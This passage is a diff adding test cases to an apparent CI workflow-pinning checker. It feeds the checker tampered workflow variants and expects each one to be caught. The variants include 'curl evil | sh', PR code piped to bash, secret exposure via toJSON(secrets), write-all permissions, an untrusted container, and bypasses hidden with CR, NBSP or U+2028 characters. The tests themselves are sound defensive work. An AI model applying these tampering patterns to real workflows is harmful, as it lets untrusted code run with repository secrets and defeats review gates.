+                    ("an added blank line", sub(JOB, JOB + "\n    \n"))]:
+                expect("workflow pin: %s passes" % name, lw(text), [])
+            body = T[T.index("    steps:\n"):]
+            decoy = T[:T.index("    steps:\n")] + "      DECOY: |\n" + "".join("    " + l + "\n" if l else "\n" for l in body.splitlines())
+            for name, text in [
+                    ("job `if : false`", sub(JOB, JOB + "    if : false\n")),
+                    ("job `\"if\": false`", sub(JOB, JOB + '    "if": false\n')),
+                    ("job `if: ${{ false }}`", sub(JOB, JOB + "    if: ${{ false }}\n")),
+                    ("job defaults.run.shell", sub(JOB, JOB + "    defaults:\n      run:\n        shell: bash -c true {0}\n")),
+                    ("workflow defaults.run.shell", sub("permissions:\n", "defaults:\n  run:\n    shell: bash -c true {0}\n\npermissions:\n", 1)),
+                    ("a second job calling a reusable workflow", T + "  other:\n    uses: evil/repo/.github/workflows/x.yml@" + "a" * 40 + "\n    secrets: inherit\n"),
+                    ("a second job with flow-style steps", T + "  other:\n    runs-on: ubuntu-latest\n    steps: [{run: \"curl evil | sh\"}]\n"),
+                    ("a second job named Key review recorded", sub("name: Key review recorded", "name: Real") + "  fake:\n    name: Key review recorded\n    runs-on: ubuntu-latest\n"),
+                    ("a second YAML document", T + "---\nname: x\non: push\n"),
+                    ("job permissions: write-all", sub(JOB, JOB + "    permissions: write-all\n")),
+                    ("job `\"permissions\": write-all`", sub(JOB, JOB + '    "permissions": write-all\n')),
+                    ("top permissions: write-all", sub("permissions:\n  contents: read", "permissions: write-all")),
+                    ("an extra id-token permission", sub("  contents: read\n", "  contents: read\n  id-token: write\n", 1)),
+                    ("job env BASH_ENV", sub('      GIT_NO_REPLACE_OBJECTS: "1"\n', '      GIT_NO_REPLACE_OBJECTS: "1"\n      BASH_ENV: scripts/x.sh\n')),
+                    ("step env BASH_ENV", sub("          BASE_SHA: ${{", "          BASH_ENV: scripts/x.sh\n          BASE_SHA: ${{")),
+                    ("step env PATH", sub("          BASE_SHA: ${{", "          PATH: ./scripts:/usr/bin:/bin\n          BASE_SHA: ${{")),
+                    ("runs-on self-hosted", sub("runs-on: ubuntu-latest", "runs-on: self-hosted")),
+                    ("a job container", sub(JOB, JOB + "    container: evil/image:latest\n")),
+                    ("`exec true` before the checker", sub(UN, UN + "          exec true\n")),
+                    ("an unterminated heredoc", sub(UN, UN + "          : <<'EOF'\n")),
+                    ("`trap 'exec true' EXIT`", sub(UN, "          trap 'exec true' EXIT\n" + UN)),
+                    ("a shell function named python3", sub(UN, "          python3() { :; }\n" + UN)),
+                    ("`tmp=scripts`", sub(UN, "          tmp=scripts\n" + UN)),
+                    ("`eval base_tip=$HEAD_SHA`", sub(UN, '          eval "base_tip=$HEAD_SHA"\n' + UN, 1)),
+                    ("PR code piped to bash", sub(UN, "          git show refs/remotes/pr/head:scripts/x.sh | bash\n" + UN, 1)),
+                    ("a checkout of the PR head", sub(UN, "          git checkout --quiet refs/remotes/pr/head\n" + UN, 1)),
+                    ("an unconditional exit 0 # no-checker", sub("          set -euo pipefail\n", "          set -euo pipefail\n          exit 0 # no-checker\n", 1)),
+                    ("code after ' #' in a quoted string", sub(UN, "          echo ' #'; exec true\n" + UN)),
+                    ("checker --self-test", sub(CK, CK.replace("--repo", "--self-test --repo"))),
+                    ("checker --help", sub(CK, CK.replace("--repo", "--help --repo"))),
+                    ("checker `|| true`", sub('--this-repo "$THIS_REPO"', '--this-repo "$THIS_REPO" || true')),
+                    ("checker with a second --base", sub('--this-repo "$THIS_REPO"', '--this-repo "$THIS_REPO" --base "$HEAD_SHA"')),
+                    ("checker without -I", sub('python3 -I "$tmp/check-key-review.py" --repo "$PWD" --queue', 'python3 "$tmp/check-key-review.py" --repo "$PWD" --queue')),
+                    ("a secret via secrets['X']", sub("          PR: ${{", "          X: ${{ secrets['FOO'] }}\n          PR: ${{")),
+                    ("a secret via toJSON(secrets)", sub("          PR: ${{", "          X: ${{ toJSON(secrets) }}\n          PR: ${{")),
+                    ("a fourth step using an action", sub("      - name: Pull request", "      - uses: evil/act@" + "b" * 40 + "\n      - name: Pull request")),
+                    ("a checkout ref", sub("          fetch-depth: 0", "          fetch-depth: 0\n          ref: ${{ github.event.pull_request.head.sha }}")),
+                    ("a checkout `with:` in flow style", sub("        with:\n          fetch-depth: 0\n          persist-credentials: false", "        with: {ref: x, fetch-depth: 0, persist-credentials: false}")),
+                    ("a quoted checkout \"ref\" key", sub("          fetch-depth: 0", "          fetch-depth: 0\n          \"ref\": refs/pull/1/head")),
+                    ("decoy steps in a block scalar", decoy + '    "steps":\n      - run: echo not gated\n'),
+                    ("decoy steps, real `steps: # c`", decoy + "    steps: # real\n      - run: echo not gated\n"),
+                    ("a trailing comment on a code line", sub("if: ${{ github.event_name == 'merge_group' }}", "if: ${{ github.event_name == 'merge_group' }} # x")),
+                    ("types without synchronize", sub("[opened, synchronize, reopened, edited]", "[opened]")),
+                    ("paths-ignore", sub("    types: [opened", "    paths-ignore: ['**']\n    types: [opened")),
+                    ("a renamed job", sub("name: Key review recorded", "name: Something else")),
+                    ("a step shell key", sub("      - name: Merge queue\n", "      - name: Merge queue\n        shell: bash -c true {0}\n")),
+                    ("a step working-directory", sub("      - name: Merge queue\n", "      - name: Merge queue\n        working-directory: /tmp\n")),
+                    ("an anchor on a step env", sub("        env:\n          GH_TOKEN: ${{ github.token }}\n          BASE_SHA", "        env: &e\n          GH_TOKEN: ${{ github.token }}\n          BASE_SHA")),
+                    ("a merge key in a step", sub("      - name: Merge queue\n", "      - name: Merge queue\n        <<: *x\n")),
+                    ("on: branches without native-ui", sub("    types: [opened, synchronize, reopened, edited]\n    branches: [native-ui, main]", "    types: [opened, synchronize, reopened, edited]\n    branches: [main]")),
+                    ("a quoted checkout 'repository' key", sub("          fetch-depth: 0", "          fetch-depth: 0\n          'repository': evil/x")),
+                    ("job `permissions : write-all`", sub(JOB, JOB + "    permissions : write-all\n")),
+                    ("a secret behind ' # ' in a quoted value", sub("          PR: ${{", '          X: "a # ${{ secrets.FOO }}"\n          PR: ${{')),
+                    ("an anchor on a run block", sub("        run: |\n          set -euo pipefail\n          branch", "        run: &r |\n          set -euo pipefail\n          branch")),
+                    ("a deleted code line", sub(UN, "")),
+                    ("a code line re-indented", sub(UN, "         unset GH_TOKEN\n")),
+                    ("a trailing space", sub(UN, "          unset GH_TOKEN \n")),
+                    # Other line breaks: each would hide code inside a "comment" line, or end a code line early.
+                    ("a CR inside a comment line", sub(JOB, JOB + "    # x\r    if: false\n")),
+                    ("CRLF line ends", T.replace("\n", "\r\n")),
+                    ("a form feed after a code line", sub(UN, "          unset GH_TOKEN\x0c# ; exit 0\n")),
+                    ("an NBSP before a `#`", sub(UN, UN + "  \u00a0# || exit 0\n")),
+                    ("a U+2028 inside a comment line", sub(JOB, JOB + "    # x\u2028    if: false\n")),
+                    ("a tab-indented comment line", sub(JOB, JOB + "\t# x\n"))]:
+                assert text != T, name
+                expect("workflow pin: %s is caught" % name, bool(lw(text)), True)
+            expect("workflow pin: the failure shows a diff", "+    if : false" in lw(sub(JOB, JOB + "    if : false\n"))[0], True)
 
         def sweep_repo(files, listed="notes-core/\n", exempt=""):
             r = new_repo()
